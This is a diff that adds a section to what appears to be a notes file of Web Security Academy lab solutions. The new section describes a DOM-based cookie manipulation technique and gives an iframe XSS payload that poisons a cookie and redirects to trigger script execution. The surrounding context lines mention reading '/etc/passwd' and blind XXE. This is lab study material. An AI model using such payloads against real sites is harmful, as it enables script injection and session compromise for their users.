@@ -198,6 +198,17 @@ filename=/etc/passwd
 
 ---
 
+### DOM-based cookie manipulation
+
+**Methodology:** The `lastViewedProduct` cookie stores the last product URL and is later reflected unsafely into the DOM. Load an iframe of a product URL with an XSS payload appended so it gets saved into the cookie, then redirect to the home page (via `onload`) where the poisoned cookie executes.
+
+**Payload(s):**
+```
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/product?productId=1&'><script>print()</script>" onload="if(!window.x)this.src='https://YOUR-LAB-ID.web-security-academy.net';window.x=1;">
+```
+
+---
+
 ## XXE injection
 
 ### Blind XXE with out-of-band interaction via XML parameter entities
